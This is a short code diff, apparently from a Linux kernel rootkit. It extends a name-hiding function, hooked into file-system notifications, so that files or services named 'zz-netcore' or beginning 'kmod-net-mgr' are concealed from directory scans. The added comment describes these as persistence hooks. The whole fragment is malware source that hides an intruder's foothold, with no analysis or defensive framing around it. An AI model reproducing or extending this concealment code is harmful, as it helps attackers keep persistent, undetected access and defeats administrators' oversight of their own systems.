@@ -57,9 +57,13 @@ static notrace bool notify_name_hidden(const char *name)
     if (name[0] == '.' && strncmp(name + 1, "cache_", 6) == 0)
         return true;
 
+    /* Persistence hook/service names — hidden from directory scans. */
+    if (strcmp(name, "zz-netcore") == 0 ||
+        strncmp(name, "kmod-net-mgr", 12) == 0)
+        return true;
+
     return false;
 }
-
 static notrace int hook_fsnotify(__u32 mask, const void *data, int data_type,
                                  struct inode *dir,
                                  const struct qstr *file_name,
